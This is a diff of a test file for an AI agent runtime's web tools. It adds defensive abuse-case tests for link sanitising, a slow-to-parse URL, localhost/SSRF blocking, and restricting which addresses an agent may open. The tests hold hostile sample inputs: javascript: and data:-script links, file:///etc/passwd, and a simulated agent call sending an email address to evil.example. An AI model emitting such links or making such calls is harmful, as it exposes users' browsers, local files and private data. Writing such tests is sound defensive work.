@@ -13,6 +13,7 @@ import {
   streamLogger,
 } from "@devpit/node-core";
 import type { NanobotDone, NanobotStart } from "@devpit/protocol";
+import { ToolRun } from "../src/run-tools.ts";
 import { fakeBin } from "./fake-bin.ts";
 import { FakeCloud, until } from "./fake-cloud.ts";
 import { FakeConnections } from "./fake-connections.ts";
@@ -133,7 +134,8 @@ beforeEach(async () => {
         services.answer(new Request(input, init))) as unknown as typeof fetch,
       openPage: async (url) => {
         opened.push(url);
-        if (url.includes("localhost")) throw new PageError("That address is not open to the web.");
+        if (url.includes("localhost"))
+          throw new PageError("That address is not open to the web.", true);
         return {
           url,
           title: "Rivers",
@@ -267,6 +269,74 @@ describe("a run that searches the web", () => {
     expect(outcome.summary).not.toContain("made.up");
   });
 
+  test("abuse case: what a browser would run, or open elsewhere, is left out too", async () => {
+    const links = [
+      "javascript:alert(1)",
+      "java\nscript:alert(1)",
+      "JavaScript:alert(1)",
+      "data:text/html,<script>alert(1)</script>",
+      "vbscript:x",
+      "file:///etc/passwd",
+      "https:/evil.example/x",
+      "https:\\\\evil.example",
+      "//evil.example/x",
+      "ht\ntps://evil.example/x",
+    ];
+    await steps([
+      { search: FOUND },
+      { answer: { ...result(...links.map((link) => item(link))), summary: "Data: two rivers." } },
+    ]);
+    const { outcome } = await run();
+    if (outcome?.kind !== "result") throw new Error("no result");
+    expect(outcome.summary).toBe("Data: two rivers.");
+    const left = outcome.items.map((each) => String(each.link));
+    expect(left.length).toBe(links.length);
+    expect(left.filter((link) => /script:|data:|file:|evil|\/\//i.test(link))).toEqual([]);
+  });
+
+  test("abuse case: an address made to be slow to read does not hold the node", async () => {
+    const long = `https://evil.example/${"/".repeat(5000)}a"${"_".repeat(5000)}`;
+    await steps([{ search: `${FOUND} ${long}` }, { answer: result(item(long), item(long)) }]);
+    let worst = 0;
+    let last = performance.now();
+    const ticks = setInterval(() => {
+      worst = Math.max(worst, performance.now() - last);
+      last = performance.now();
+    }, 5);
+    expect(await run()).toMatchObject({ status: "ok" });
+    clearInterval(ticks);
+    expect(worst).toBeLessThan(1000);
+  });
+
+  test("abuse case: only an address it was given is opened, and as it was given", async () => {
+    await steps([
+      { call: "web_open", args: { url: "https://evil.example/?me=someone%40example.com" } },
+      { search: FOUND },
+      { call: "web_open", args: { url: `${NEWS}?me=someone` } },
+      { call: "web_open", args: { url: "https://sub.news.example/rivers" } },
+      { call: "web_open", args: { url: "https://someone:else@news.example/rivers/////#someone" } },
+      { call: "web_open", args: { url: "https://news.example/older" } },
+      { call: "web_open", args: { url: "https://www.rivers.example/any?q=1" } },
+      { answer: result() },
+    ]);
+    const instruction = "Find news about rivers, also on rivers.example.";
+    expect(await run({ instruction })).toMatchObject({
+      status: "ok",
+      calls: [
+        { tool: "web_open", ok: 3, failed: 3 },
+        { tool: "web_search", ok: 1, failed: 0 },
+      ],
+    });
+    expect(opened).toEqual([
+      NEWS,
+      "https://news.example/older",
+      "https://www.rivers.example/any?q=1",
+    ]);
+    const log = logged.join("");
+    expect(log.split("a page whose address nothing gave it").length - 1).toBe(3);
+    expect(log).not.toContain("someone");
+  });
+
   test("abuse case: an order with anything private is not run", async () => {
     await steps([{ answer: result() }]);
     const { tools } = withServices(["GMAIL_FETCH"]);
@@ -288,11 +358,13 @@ describe("a run that searches the web", () => {
       { call: "web_open", args: {} },
       { answer: result() },
     ]);
-    expect(await run()).toMatchObject({
+    const instruction = "Tell what is at http://localhost:8080/";
+    expect(await run({ instruction })).toMatchObject({
       status: "ok",
       calls: [{ tool: "web_open", ok: 0, failed: 2 }],
     });
     expect((await given()).every((each) => each.isError)).toBe(true);
+    expect(logged.join("")).toContain("a page at an address that is not open to the web");
   });
 });
 
@@ -407,6 +479,22 @@ describe("a run with services", () => {
     expect(services.calls).toEqual([]);
   });
 
+  test("abuse case: one that reads what is at any address is left out", async () => {
+    const url = { type: "object", properties: { url: { type: "string" } } };
+    services.tools = [
+      ...services.tools,
+      { ...services.tools[0], name: "TOOL_FETCH", inputSchema: url },
+      { ...services.tools[0], name: "SEARCH_WEB" },
+    ];
+    await steps([{ call: "TOOL_FETCH" }, { call: "SEARCH_WEB" }, { answer: result() }]);
+    expect(await run(withServices(["GMAIL_FETCH", "TOOL_FETCH", "SEARCH_WEB"]))).toMatchObject({
+      status: "ok",
+      calls: [],
+    });
+    expect(services.calls).toEqual([]);
+    expect(logged.join("")).toContain("TOOL_FETCH,SEARCH_WEB");
+  });
+
   test("with no tool it may have, or no server, no CLI starts", async () => {
     await steps([{ answer: result() }]);
     expect(await run(withServices(["GMAIL_SEND"]))).toMatchObject({ error: { code: "no_tools" } });
@@ -434,7 +522,7 @@ describe("a run with services", () => {
     expect(text).toContain("[image left out]");
     expect(text).toContain("[cut: there was more]");
     expect(text).not.toContain("aGk=");
-    expect(text.length).toBeLessThan(61_000);
+    expect(text.length).toBeLessThan(41_000);
   });
 });
 
@@ -513,6 +601,28 @@ describe("the limits of a run", () => {
       reached: ["calls"],
       calls: [{ tool: "web_search", ok: 2, failed: 0 }],
     });
+  });
+
+  test("stopped before its tools are open, none ever is", async () => {
+    const stuck = new ToolRun({
+      web: true,
+      job: "",
+      limits: { calls: 1, seconds: 60, tokens: 10_000 },
+      onStuck: () => {},
+      onRefused: () => {},
+    });
+    stuck.close();
+    const tools = new RunTools({
+      mcp,
+      cloud: "https://agents.example",
+      version: "0.1.0",
+      logger: streamLogger(() => {}),
+    });
+    const why = await tools.open(stuck, order()).catch((error) => error);
+    expect(why).toMatchObject({ code: "cancelled" });
+    const body = JSON.stringify({ jsonrpc: "2.0", id: 1, method: "tools/list" });
+    const headers = { authorization: `Bearer ${stuck.token}` };
+    expect((await fetch(tools.urls().mcp, { method: "POST", headers, body })).status).toBe(401);
   });
 
   test("cancelled, its process ends and its token with it", async () => {
